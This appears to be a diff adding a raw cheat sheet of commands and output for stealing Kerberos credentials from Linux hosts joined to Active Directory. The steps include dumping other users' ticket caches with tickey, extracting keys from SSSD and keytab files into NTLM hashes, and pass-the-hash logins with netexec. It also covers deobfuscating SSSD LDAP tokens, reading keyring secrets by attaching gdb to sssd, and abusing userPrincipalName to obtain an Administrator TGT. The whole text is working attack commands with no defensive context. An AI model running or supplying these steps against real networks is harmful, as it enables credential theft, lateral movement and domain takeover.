@@ -1,0 +1,76 @@
+$ ls /tmp/ | grep krb5cc
+krb5cc_1000
+krb5cc_1569901113
+krb5cc_1569901115
+$ export KRB5CCNAME=/tmp/krb5cc_1569901115
+git clone https://github.com/TarlogicSecurity/tickey
+cd tickey/tickey
+make CONF=Release
+[root@Lab-LSV01 /]# /tmp/tickey -i
+[*] krb5 ccache_name = KEYRING:session:sess_%{uid}
+[+] root detected, so... DUMP ALL THE TICKETS!!
+[*] Trying to inject in tarlogic[1000] session...
+[+] Successful injection at process 25723 of tarlogic[1000],look for tickets in /tmp/__krb_1000.ccache
+[*] Trying to inject in velociraptor[1120601115] session...
+[+] Successful injection at process 25794 of velociraptor[1120601115],look for tickets in /tmp/__krb_1120601115.ccache
+[*] Trying to inject in trex[1120601113] session...
+[+] Successful injection at process 25820 of trex[1120601113],look for tickets in /tmp/__krb_1120601113.ccache
+[X] [uid:0] Error retrieving tickets
+git clone https://github.com/fireeye/SSSDKCMExtractor
+python3 SSSDKCMExtractor.py --database secrets.ldb --key secrets.mkey
+git clone https://github.com/its-a-feature/KeytabParser
+python KeytabParser.py /etc/krb5.keytab
+klist -k /etc/krb5.keytab
+$ klist.exe -t -K -e -k FILE:C:\Users\User\downloads\krb5.keytab
+[26] Service principal: host/COMPUTER@DOMAIN
+KVNO: 25
+Key type: 23
+Key: 31d6cfe0d16ae931b73c59d7e0c089c0
+Time stamp: Oct 07,  2019 09:12:02
+$ python3 keytabextract.py krb5.keytab
+[!] No RC4-HMAC located. Unable to extract NTLM hashes. # No luck
+[+] Keytab File successfully imported.
+REALM : DOMAIN
+SERVICE PRINCIPAL : host/computer.domain
+NTLM HASH : 31d6cfe0d16ae931b73c59d7e0c089c0 # Lucky
+./bifrost -action dump -source keytab -path test
+$ netexec 10.XXX.XXX.XXX -u 'COMPUTER$' -H "31d6cfe0d16ae931b73c59d7e0c089c0" -d "DOMAIN"
+10.XXX.XXX.XXX:445 HOSTNAME-01   [+] DOMAIN\COMPUTER$ 31d6cfe0d16ae931b73c59d7e0c089c0
+[sssd]
+config_file_version = 2
+[domain/LDAP]
+ldap_uri = ldap://127.0.0.1
+ldap_search_base = ou=People,dc=srv,dc=world
+ldap_default_authtok_type = obfuscated_password
+ldap_default_authtok = [BASE64_ENCODED_TOKEN]
+./sss_deobfuscate [ldap_default_authtok_base64_encoded]
+./sss_deobfuscate AAAQABagVAjf9KgUyIxTw3A+HUfbig7N1+L0qtY4xAULt2GYHFc1B3CBWGAE9ArooklBkpxQtROiyCGDQH+VzLHYmiIAAQID
+[domain/domain.local]
+cache_credentials = True
+ipa_domain = domain.local
+id_provider = ipa
+auth_provider = ipa
+access_provider = ipa
+chpass_provider = ipa
+ipa_server = _srv_, server.domain.local
+krb5_store_password_if_offline = true
+gdb -p <PID_OF_SSSD>
+call system("keyctl show > /tmp/output")
+Session Keyring
+237034099 --alswrv      0     0  keyring: _ses
+689325199 --alswrv      0     0   \_ user: user@domain.local
+call system("keyctl print 689325199 > /tmp/output")
+./gssapi-abuse.py -d grandline.local enum -u username -p 'P@ssw0rd'
+bloodyAD --host "dc1.domain.local" -d "domain.local" -u 'username' -p 'P@ssw0rd' set object username userPrincipalName -v 'administrator'
+getTGT.py -dc-ip "10.10.10.10" "domain.local"/"username":'P@ssw0rd' -principalType NT_ENTERPRISE
+.\Rubeus.exe asktgt /user:Administrator /password:Password /principalType:enterprise
+[libdefaults]
+default_realm = DOMAIN.LOCAL
+[realms]
+DOMAIN.LOCAL = {
+kdc = dc1.domain.local
+[domain_realm]
+.domain.local = DOMAIN.LOCAL
+domain.local = DOMAIN.LOCAL
+export KRB5CCNAME=username.ccache
+ssh -vv -K username@domain.local@linux.domain.local
